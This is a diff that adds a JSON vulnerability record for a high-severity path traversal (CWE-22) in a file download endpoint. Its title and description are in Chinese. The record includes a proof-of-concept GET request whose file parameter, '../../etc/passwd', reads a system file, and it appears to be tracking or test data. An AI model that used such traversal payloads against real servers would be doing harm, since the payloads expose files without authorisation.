@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0006",
+  "vuln_type": "path_traversal",
+  "cwe": "CWE-22",
+  "title": "文件下载接口路径穿越",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "files.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://files.example.com/download?file=..%2F..%2Fetc%2Fpasswd",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://files.example.com/"
+    },
+    "query": {"file": "../../etc/passwd"},
+    "client_ip": "203.0.113.88"
+  },
+  "description": "file 参数未做路径规范化校验"
+}
